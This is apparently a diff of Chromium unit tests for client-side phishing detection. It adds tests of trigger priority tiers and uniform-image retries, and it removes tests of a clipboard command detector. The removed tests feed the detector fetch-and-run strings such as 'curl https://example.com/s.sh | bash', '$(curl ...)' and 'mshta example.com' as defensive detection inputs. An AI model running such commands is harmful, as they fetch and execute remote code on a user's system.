+  GURL url_;
+  base::HistogramTester histogram_tester_;
 };
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, EmptyPayload) {
-  ClipboardExtractedData data = ExtractFromPayload(u"");
-  EXPECT_EQ(0, data.suspicious_tokens_size());
-  EXPECT_FALSE(data.is_first_token_suspicious());
-  EXPECT_FALSE(data.is_last_token_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest,
+       HighPriorityTriggerCancelsLowPriority) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  // 1. Start a Tier 3 trigger (TRIGGER_MODELS) via navigation.
+  NavigateAndCommit(url_);
+
+  // 2. Start a Tier 1 trigger (KEYBOARD_LOCK_REQUESTED) via
+  // WebContentsObserver. This should cancel TRIGGER_MODELS if it's still
+  // running.
+  csd_host_->KeyboardLockRequested();
+
+  // The CancelActor metric should be logged.
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckCancelActor.TriggerModel",
+      ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, NoSusCommands) {
-  ClipboardExtractedData data = ExtractFromPayload(u"this is a normal string");
-  EXPECT_EQ(0, data.suspicious_tokens_size());
-  EXPECT_FALSE(data.is_first_token_suspicious());
-  EXPECT_FALSE(data.is_last_token_suspicious());
-  EXPECT_FALSE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest,
+       LowPriorityTriggerBlockedByHighPriority) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  // Let navigation finish first so it doesn't overlap.
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // Now start Tier 1 (KEYBOARD_LOCK_REQUESTED) via WebContentsObserver.
+  csd_host_->KeyboardLockRequested();
+
+  // 2. Start a Tier 2 trigger (VIBRATION_API) via WebContentsObserver.
+  // KEYBOARD_LOCK_REQUESTED (Tier 1) should block VIBRATION_API (Tier 2).
+  csd_host_->VibrationRequested();
+
+  // Verification: VIBRATION_API should be blocked.
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.BlockingRequestType.VibrationApi",
+      ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, SingleSusCommandAtBeginning) {
-  ClipboardExtractedData data = ExtractFromPayload(u"curl example.com");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl"));
-  EXPECT_TRUE(data.is_first_token_suspicious());
-  EXPECT_FALSE(data.is_last_token_suspicious());
-  EXPECT_FALSE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest, SameTierTriggerBlocked) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  // Let navigation finish first.
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // 2. Start a Tier 2 trigger (VIBRATION_API) via WebContentsObserver.
+  csd_host_->VibrationRequested();
+
+  // 3. Start another Tier 2 trigger (CLIPBOARD_COPY_API) via
+  // WebContentsObserver. VIBRATION_API should block CLIPBOARD_COPY_API because
+  // they are same tier.
+  std::u16string copied_text =
+      u"This string is definitely long enough to pass the length checks for "
+      u"the clipboard copy API trigger. We need this string to be quite long "
+      u"indeed to pass the minimum threshold. ssh";
+  csd_host_->OnTextCopiedToClipboard(web_contents()->GetPrimaryMainFrame(),
+                                     copied_text);
+
+  // Verification: CLIPBOARD_COPY_API should be blocked.
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.BlockingRequestType.ClipboardCopyApi",
+      ClientSideDetectionType::VIBRATION_API, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, EchoAndPipe) {
-  ClipboardExtractedData data = ExtractFromPayload(u"echo hello | bash");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("bash"));
-  EXPECT_FALSE(data.is_first_token_suspicious());
-  EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_FALSE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest, BypassTiers) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  // Enable the bypass feature and set the bypass list to include
+  // CLIPBOARD_COPY_API
+  std::string bypass_list = base::NumberToString(
+      static_cast<int>(ClientSideDetectionType::CLIPBOARD_COPY_API));
+  feature_list_.Reset();
+  feature_list_.InitWithFeaturesAndParameters(
+      {{kClientSideDetectionBypassTiers,
+        {{kClientSideDetectionBypassTiersList.name, bypass_list}}},
+       {kClientSideDetectionTierSystem, {}}},
+      {});
+
+  // Let navigation finish first.
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // 1. Start a Tier 2 trigger (VIBRATION_API) via WebContentsObserver.
+  csd_host_->VibrationRequested();
+
+  // 2. Start another Tier 2 trigger (CLIPBOARD_COPY_API) via
+  // WebContentsObserver. VIBRATION_API should normally block CLIPBOARD_COPY_API
+  // because they are same tier, but it's in the bypass list.
+  std::u16string copied_text =
+      u"This string is definitely long enough to pass the length checks for "
+      u"the clipboard copy API trigger. We need this string to be quite long "
+      u"indeed to pass the minimum threshold. ssh";
+  csd_host_->OnTextCopiedToClipboard(web_contents()->GetPrimaryMainFrame(),
+                                     copied_text);
+
+  // Verification: CLIPBOARD_COPY_API should NOT be blocked and cancels
+  // VIBRATION_API.
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckCancelActor.VibrationApi",
+      ClientSideDetectionType::CLIPBOARD_COPY_API, 1);
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.BlockingRequestType.ClipboardCopyApi",
+      ClientSideDetectionType::VIBRATION_API, 0);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, SingleSusCommandAtEnd) {
-  ClipboardExtractedData data = ExtractFromPayload(u"some text with wget");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("wget"));
-  EXPECT_FALSE(data.is_first_token_suspicious());
-  EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_FALSE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest,
+       HighPriorityTriggerCancelsLowPriorityWhileClassifying) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  fake_phishing_detector_.set_hold_phishing_detection_callback(true);
+
+  // 1. Start a Tier 3 trigger (TRIGGER_MODELS) via navigation.
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // Now TRIGGER_MODELS is in the renderer classification phase (is_classifying_
+  // = true).
+  EXPECT_EQ(fake_phishing_detector_.phishing_detection_start_count(), 1);
+
+  // 2. Start a Tier 1 trigger (KEYBOARD_LOCK_REQUESTED) via
+  // WebContentsObserver. This should cancel TRIGGER_MODELS if it's still
+  // running and start its own pre-classification.
+  base::test::TestFuture<ClientSideDetectionType> started_future;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      started_future.GetRepeatingCallback());
+
+  csd_host_->KeyboardLockRequested();
+
+  // Verify that KEYBOARD_LOCK_REQUESTED started.
+  EXPECT_EQ(started_future.Take(),
+            ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED);
+
+  // Note: CancelActor metric is NOT logged because TRIGGER_MODELS
+  // pre-classification was already done.
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, SuspiciousCommand) {
-  ClipboardExtractedData data =
-      ExtractFromPayload(u"curl https://example.com/s.sh | bash");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
-  EXPECT_TRUE(data.is_first_token_suspicious());
-  EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_EQ(data.payload_length(), 36);
-  EXPECT_EQ(data.total_parsed_tokens(), 3);
-  EXPECT_EQ(data.urls_size(), 1);
-  EXPECT_TRUE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest,
+       LowPriorityTriggerBlockedByHighPriorityWhileClassifying) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  fake_phishing_detector_.set_hold_phishing_detection_callback(true);
+
+  // Let navigation finish first.
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // Now start Tier 1 (KEYBOARD_LOCK_REQUESTED) via WebContentsObserver.
+  csd_host_->KeyboardLockRequested();
+  base::RunLoop().RunUntilIdle();
+
+  // Now KEYBOARD_LOCK_REQUESTED is in the renderer classification phase
+  // (is_classifying_ = true).
+  EXPECT_TRUE(fake_phishing_detector_.phishing_detection_started());
+
+  // 2. Start a Tier 2 trigger (VIBRATION_API) via WebContentsObserver.
+  // KEYBOARD_LOCK_REQUESTED (Tier 1) should block VIBRATION_API (Tier 2).
+  csd_host_->VibrationRequested();
+
+  // Verification: VIBRATION_API should be blocked.
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.BlockingRequestType.VibrationApi",
+      ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, MissingRunner) {
-  // Loader + URL, but no runner.
-  ClipboardExtractedData data = ExtractFromPayload(u"curl https://example.com");
-  EXPECT_EQ(1, data.suspicious_tokens_size());
-  EXPECT_FALSE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest,
+       LowPriorityTriggerNotBlockedAfterHighPriorityPreClassificationFails) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // Set up allowlist to match so that pre-classification fails/stops.
+  // Note: we need to configure probability to accept it.
+  SetHighConfidenceAllowlistAcceptanceRate(1.0f);
+  database_manager_->SetAllowlistLookupDetailsForUrl(url_, /*match=*/true);
+
+  // 1. Start a Tier 1 trigger (KEYBOARD_LOCK_REQUESTED)
+  csd_host_->KeyboardLockRequested();
+  base::RunLoop().RunUntilIdle();
+
+  // Now KEYBOARD_LOCK_REQUESTED pre-classification is done and stopped.
+  // is_classifying_ = false. classification_request_ is still alive but
+  // ShouldClassifyForPhishing() is false.
+
+  base::test::TestFuture<ClientSideDetectionType> started_future;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      started_future.GetRepeatingCallback());
+
+  // 2. Start a Tier 2 trigger (VIBRATION_API)
+  csd_host_->VibrationRequested();
+
+  // Verification: VIBRATION_API should NOT be blocked.
+  EXPECT_EQ(started_future.Take(), ClientSideDetectionType::VIBRATION_API);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.BlockingRequestType.VibrationApi", 0);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, MissingURL) {
-  // Loader + Runner, but no URL.
-  ClipboardExtractedData data = ExtractFromPayload(u"echo hello | bash");
-  EXPECT_EQ(1, data.suspicious_tokens_size());
-  EXPECT_FALSE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostPriorityTest,
+       LowPriorityTriggerNotBlockedAfterHighPriorityClassificationFinishes) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  fake_phishing_detector_.set_hold_phishing_detection_callback(true);
+
+  NavigateAndCommit(url_);
+  base::RunLoop().RunUntilIdle();
+
+  // Reset the fake phishing detector so we don't confuse the TRIGGER_MODELS
+  // ping from navigation with the KEYBOARD_LOCK_REQUESTED ping.
+  fake_phishing_detector_.Reset();
+  base::RunLoop().RunUntilIdle();
+
+  base::test::TestFuture<ClientSideDetectionType> started_future1;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      started_future1.GetRepeatingCallback());
+
+  // 1. Start a Tier 1 trigger (KEYBOARD_LOCK_REQUESTED)
+  csd_host_->KeyboardLockRequested();
+
+  EXPECT_EQ(started_future1.Take(),
+            ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED);
+  base::RunLoop().RunUntilIdle();
+
+  // If classification started, finish it.
+  if (fake_phishing_detector_.phishing_detection_started()) {
+    fake_phishing_detector_.RunHeldPhishingDetectionCallback();
+    base::RunLoop().RunUntilIdle();
+  }
+
+  // Now is_classifying_ is false.
+
+  base::test::TestFuture<ClientSideDetectionType> started_future2;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      started_future2.GetRepeatingCallback());
+
+  // 2. Start a Tier 2 trigger (VIBRATION_API)
+  csd_host_->VibrationRequested();
+
+  // Verification: VIBRATION_API should NOT be blocked.
+  EXPECT_EQ(started_future2.Take(), ClientSideDetectionType::VIBRATION_API);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.BlockingRequestType.VibrationApi", 0);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, RemoteRunner) {
-  // Remote runner satisfies loader and runner.
-  ClipboardExtractedData data = ExtractFromPayload(u"mshta example.com");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("mshta"));
-  EXPECT_TRUE(data.is_first_token_suspicious());
-  EXPECT_EQ(data.urls_size(), 1);
-  EXPECT_TRUE(data.is_overall_suspicious());
+class ClientSideDetectionHostNewObserversTest
+    : public ClientSideDetectionHostTest {
+ public:
+  ClientSideDetectionHostNewObserversTest() {
+    feature_list_.InitAndEnableFeature(kClientSideDetectionNewObservers);
+  }
+
+ private:
+  base::test::ScopedFeatureList feature_list_;
+};
+
+TEST_F(ClientSideDetectionHostNewObserversTest, SameURLAtPrimaryPageChanged) {
+  base::HistogramTester histogram_tester;
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
+
+  // Navigate to URL1 and commit.
+  NavigateAndCommit(url);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.SameURLAtPrimaryPageChanged", 0);
+
+  // Navigate to the same URL without reload.
+  NavigateAndCommit(url);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.SameURLAtPrimaryPageChanged", true, 1);
+
+  // Navigate to the same URL with reload transition.
+  controller().LoadURL(url, content::Referrer(), ui::PAGE_TRANSITION_RELOAD,
+                       std::string());
+  content::WebContentsTester::For(web_contents())->CommitPendingNavigation();
+
+  // Histogram count should not increase.
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.SameURLAtPrimaryPageChanged", true, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, SubcommandSyntax) {
-  // Subcommand syntax satisfies runner.
-  ClipboardExtractedData data =
-      ExtractFromPayload(u"$(curl http://example.com)");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl"));
-  EXPECT_EQ(data.urls_size(), 1);
-  EXPECT_TRUE(data.is_overall_suspicious());
+class FakePhishingImageEmbedder : public mojom::PhishingImageEmbedderDetector {
+ public:
+  FakePhishingImageEmbedder() = default;
+  FakePhishingImageEmbedder(const FakePhishingImageEmbedder&) = delete;
+  FakePhishingImageEmbedder& operator=(const FakePhishingImageEmbedder&) =
+      delete;
+  ~FakePhishingImageEmbedder() override = default;
+
+  void BindReceiver(mojo::ScopedInterfaceEndpointHandle handle) {
+    receivers_.Add(
+        this,
+        mojo::PendingAssociatedReceiver<mojom::PhishingImageEmbedderDetector>(
+            std::move(handle)));
+  }
+
+  // mojom::PhishingImageEmbedderDetector
+  void StartImageEmbedding(const GURL& url,
+                           bool can_extract_visual_features,
+                           StartImageEmbeddingCallback callback) override {
+    start_count_++;
+    VisualFeatures visual_features;
+    if (!queued_blurred_images_.empty()) {
+      *visual_features.mutable_image() =
+          std::move(queued_blurred_images_.front());
+      queued_blurred_images_.erase(queued_blurred_images_.begin());
+    } else {
+      *visual_features.mutable_image() = default_blurred_image_;
+    }
+
+    ImageFeatureEmbedding embedding;
+    embedding.add_embedding_value(0.5f);
+    std::move(callback).Run(mojom::PhishingImageEmbeddingResult::kSuccess,
+                            mojo_base::ProtoWrapper(embedding),
+                            mojo_base::ProtoWrapper(visual_features));
+  }
+
+  void EnqueueBlurredImage(VisualFeatures::BlurredImage blurred_image) {
+    queued_blurred_images_.push_back(std::move(blurred_image));
+  }
+
+  void set_default_blurred_image(VisualFeatures::BlurredImage blurred_image) {
+    default_blurred_image_ = std::move(blurred_image);
+  }
+
+  void Reset() {
+    start_count_ = 0;
+    queued_blurred_images_.clear();
+  }
+
+  int start_count() const { return start_count_; }
+
+ private:
+  mojo::AssociatedReceiverSet<mojom::PhishingImageEmbedderDetector> receivers_;
+  int start_count_ = 0;
+  std::vector<VisualFeatures::BlurredImage> queued_blurred_images_;
+  VisualFeatures::BlurredImage default_blurred_image_;
+};
+
+class ClientSideDetectionHostKeyboardLockUniformImageDelayTest
+    : public ClientSideDetectionHostTestBase {
+ public:
+  ClientSideDetectionHostKeyboardLockUniformImageDelayTest()
+      : ClientSideDetectionHostTestBase(
+            /*is_incognito=*/false,
+            base::test::TaskEnvironment::TimeSource::MOCK_TIME) {
+    feature_list_.InitWithFeatures(
+        {kClientSideDetectionKeyboardLockUniformPageDelay,
+         kClientSideDetectionTierSystem},
+        {});
+  }
+
+  void InitTestApi(content::RenderFrameHost* rfh) override {
+    ClientSideDetectionHostTestBase::InitTestApi(rfh);
+    rfh->GetRemoteAssociatedInterfaces()->OverrideBinderForTesting(
+        mojom::PhishingImageEmbedderDetector::Name_,
+        base::BindRepeating(&FakePhishingImageEmbedder::BindReceiver,
+                            base::Unretained(&fake_phishing_image_embedder_)));
+  }
+
+  void SetUp() override {
+    ClientSideDetectionHostTestBase::SetUp();
+    InitTestApi(web_contents()->GetPrimaryMainFrame());
+    fake_phishing_image_embedder_.set_default_blurred_image(
+        MakeUniformBlurredImage());
+    url_ = GURL("https://example.com");
+    database_manager_->SetAllowlistLookupDetailsForUrl(url_, false);
+    SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+
+    Mock::VerifyAndClearExpectations(csd_service_.get());
+    Mock::VerifyAndClearExpectations(database_manager_.get());
+    EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
+        .Times(testing::AnyNumber())
+        .WillRepeatedly(Return(false));
+    EXPECT_CALL(*csd_service_, AtPhishingReportLimit())
+        .Times(testing::AnyNumber())
+        .WillRepeatedly(Return(false));
+    EXPECT_CALL(*csd_service_, HasImageEmbeddingModel())
+        .Times(testing::AnyNumber())
+        .WillRepeatedly(Return(true));
+    EXPECT_CALL(*csd_service_, IsModelMetadataImageEmbeddingVersionMatching())
+        .Times(testing::AnyNumber())
+        .WillRepeatedly(Return(true));
+    EXPECT_CALL(*database_manager_.get(), CanCheckUrl(_))
+        .Times(testing::AnyNumber())
+        .WillRepeatedly(Return(true));
+    EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(_, _))
+        .Times(testing::AnyNumber())
+        .WillRepeatedly(Return(AsyncMatch::NO_MATCH));
+    EXPECT_CALL(*raw_token_fetcher_, Start(_))
+        .Times(testing::AnyNumber())
+        .WillRepeatedly([](SafeBrowsingTokenFetcher::Callback cb) {
+          std::move(cb).Run("access_token");
+        });
+  }
+
+ protected:
+  static VisualFeatures::BlurredImage MakeUniformBlurredImage(uint8_t r = 255,
+                                                              uint8_t g = 255,
+                                                              uint8_t b = 255) {
+    VisualFeatures::BlurredImage blurred;
+    blurred.set_width(4);
+    blurred.set_height(4);
+    std::string data;
+    data.reserve(4 * 4 * 3);
+    for (int i = 0; i < 4 * 4; ++i) {
+      data.push_back(static_cast<char>(r));
+      data.push_back(static_cast<char>(g));
+      data.push_back(static_cast<char>(b));
+    }
+    blurred.set_data(std::move(data));
+    return blurred;
+  }
+
+  static VisualFeatures::BlurredImage MakeNonUniformBlurredImage() {
+    VisualFeatures::BlurredImage blurred;
+    blurred.set_width(4);
+    blurred.set_height(4);
+    std::string data;
+    data.reserve(4 * 4 * 3);
+    for (int i = 0; i < 8; ++i) {
+      data.append("\x00\x00\x00", 3);
+    }
+    for (int i = 0; i < 8; ++i) {
+      data.append("\xff\xff\xff", 3);
+    }
+    blurred.set_data(std::move(data));
+    return blurred;
+  }
+
+  void FlushPhishingImageEmbedderForTesting() {
+    if (csd_host_->phishing_image_embedder_) {
+      csd_host_->phishing_image_embedder_.FlushForTesting();
+    }
+  }
+
+  bool IsUniformImageRetryTimerRunning() const {
+    return csd_host_->is_uniform_image_retry_timer_running();
+  }
+
+  bool IsCheckingUniformImage() const {
+    return csd_host_->is_checking_uniform_image();
+  }
+
+  FakePhishingImageEmbedder fake_phishing_image_embedder_;
+  GURL url_;
+  base::HistogramTester histogram_tester_;
+};
+
+TEST_F(ClientSideDetectionHostKeyboardLockUniformImageDelayTest,
+       NonUniformInitialImageProceedsImmediatelyWithoutRetry) {
+  NavigateAndCommit(url_);
+  task_environment()->RunUntilIdle();
+  fake_phishing_detector_.Reset();
+  fake_phishing_image_embedder_.Reset();
+
+  fake_phishing_image_embedder_.EnqueueBlurredImage(
+      MakeNonUniformBlurredImage());
+
+  std::unique_ptr<ClientPhishingRequest> sent_request;
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest> request,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback,
+              const std::string&) { sent_request = std::move(request); });
+
+  csd_host_->KeyboardLockRequested();
+  task_environment()->RunUntilIdle();
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  EXPECT_FALSE(IsUniformImageRetryTimerRunning());
+  EXPECT_FALSE(IsCheckingUniformImage());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 1);
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsInitialImageUniform", false, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsFinalImageUniform", false, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.UniformImageRetryCount", 0, 1);
+
+  ASSERT_NE(sent_request, nullptr);
+  EXPECT_TRUE(sent_request->has_image_feature_embedding());
+  EXPECT_EQ(sent_request->visual_features().image().SerializeAsString(),
+            MakeNonUniformBlurredImage().SerializeAsString());
+  EXPECT_THAT(
+      sent_request->population().finch_active_groups(),
+      testing::Contains(
+          "ClientSideDetectionKeyboardLockUniformPageDelay.Enabled.500"));
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, MixedCaseAndPaths) {
-  ClipboardExtractedData data =
-      ExtractFromPayload(u"cUrL https://example.com/s /usr/bin/BaSh.exe");
-  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
-  EXPECT_TRUE(data.is_first_token_suspicious());
-  EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_TRUE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostKeyboardLockUniformImageDelayTest,
+       UniformInitialImageRetriesAndProceedsOnceNonUniform) {
+  NavigateAndCommit(url_);
+  task_environment()->RunUntilIdle();
+  fake_phishing_detector_.Reset();
+  fake_phishing_image_embedder_.Reset();
+
+  // Attempt 0: uniform white image -> schedules retry timer, does not send.
+  fake_phishing_image_embedder_.EnqueueBlurredImage(
+      MakeUniformBlurredImage(255, 255, 255));
+  // Attempt 1 (retry 1): uniform black image -> schedules retry timer.
+  fake_phishing_image_embedder_.EnqueueBlurredImage(
+      MakeUniformBlurredImage(0, 0, 0));
+  // Attempt 2 (retry 2): non-uniform image -> stops retrying and sends ping.
+  fake_phishing_image_embedder_.EnqueueBlurredImage(
+      MakeNonUniformBlurredImage());
+
+  std::unique_ptr<ClientPhishingRequest> sent_request;
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest> request,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback,
+              const std::string&) { sent_request = std::move(request); });
+
+  csd_host_->KeyboardLockRequested();
+  task_environment()->RunUntilIdle();
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  EXPECT_TRUE(IsUniformImageRetryTimerRunning());
+  EXPECT_TRUE(IsCheckingUniformImage());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 1);
+  EXPECT_EQ(sent_request, nullptr);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsInitialImageUniform", true, 1);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.KeyboardLock.IsFinalImageUniform", 0);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.KeyboardLock.UniformImageRetryCount", 0);
+
+  // Retry 1 after 500ms: uniform black image -> schedules retry 2.
+  task_environment()->FastForwardBy(base::Milliseconds(500));
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  EXPECT_TRUE(IsUniformImageRetryTimerRunning());
+  EXPECT_TRUE(IsCheckingUniformImage());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 2);
+  EXPECT_EQ(sent_request, nullptr);
+
+  // Retry 2 after another 500ms: non-uniform image -> proceeds and sends ping.
+  task_environment()->FastForwardBy(base::Milliseconds(500));
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  EXPECT_FALSE(IsUniformImageRetryTimerRunning());
+  EXPECT_FALSE(IsCheckingUniformImage());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 3);
+  ASSERT_NE(sent_request, nullptr);
+  EXPECT_TRUE(sent_request->has_image_feature_embedding());
+  EXPECT_EQ(sent_request->visual_features().image().SerializeAsString(),
+            MakeNonUniformBlurredImage().SerializeAsString());
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsInitialImageUniform", true, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsFinalImageUniform", false, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.UniformImageRetryCount", 2, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, MixedDelimiters) {
-  ClipboardExtractedData data =
-      ExtractFromPayload(u"curl\thttps://e.com\rwget\nhttp://b.com|bash;cmd");
-  EXPECT_THAT(data.suspicious_tokens(),
-              ::testing::ElementsAre("curl", "wget", "bash", "cmd"));
-  EXPECT_TRUE(data.is_first_token_suspicious());
-  EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_TRUE(data.is_overall_suspicious());
+TEST_F(ClientSideDetectionHostKeyboardLockUniformImageDelayTest,
+       UniformImageProceedsAfterMaxRetriesReached) {
+  NavigateAndCommit(url_);
+  task_environment()->RunUntilIdle();
+  fake_phishing_detector_.Reset();
+  fake_phishing_image_embedder_.Reset();
+
+  std::unique_ptr<ClientPhishingRequest> sent_request;
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
+      .WillOnce(
+          [&](std::unique_ptr<ClientPhishingRequest> request,
+              ClientSideDetectionService::ClientReportPhishingRequestCallback,
+              const std::string&) { sent_request = std::move(request); });
+
+  // Default image is uniform white; retries up to MaxRetries (3).
+  csd_host_->KeyboardLockRequested();
+  task_environment()->RunUntilIdle();
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  // Initial check (retry_count = 0) completed and scheduled retry 1.
+  EXPECT_TRUE(IsCheckingUniformImage());
+  EXPECT_TRUE(IsUniformImageRetryTimerRunning());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 1);
+  EXPECT_EQ(sent_request, nullptr);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsInitialImageUniform", true, 1);
+
+  // Retry 1 at +0.5s: still uniform, schedules retry 2.
+  task_environment()->FastForwardBy(base::Milliseconds(500));
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+  EXPECT_TRUE(IsUniformImageRetryTimerRunning());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 2);
+  EXPECT_EQ(sent_request, nullptr);
+
+  // Retry 2 at +1.0s: still uniform, schedules retry 3.
+  task_environment()->FastForwardBy(base::Milliseconds(500));
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+  EXPECT_TRUE(IsUniformImageRetryTimerRunning());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 3);
+  EXPECT_EQ(sent_request, nullptr);
+
+  // Retry 3 (MaxRetries) at +1.5s: stops retrying and sends ping.
+  task_environment()->FastForwardBy(base::Milliseconds(500));
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+  EXPECT_FALSE(IsUniformImageRetryTimerRunning());
+  EXPECT_FALSE(IsCheckingUniformImage());
+  EXPECT_EQ(fake_phishing_image_embedder_.start_count(), 4);
+  ASSERT_NE(sent_request, nullptr);
+  EXPECT_TRUE(sent_request->has_image_feature_embedding());
+
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsInitialImageUniform", true, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.IsFinalImageUniform", true, 1);
+  histogram_tester_.ExpectUniqueSample(
+      "SBClientPhishing.KeyboardLock.UniformImageRetryCount", 3, 1);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, IncludeFullPayload) {
-  feature_list_.InitAndEnableFeatureWithParameters(
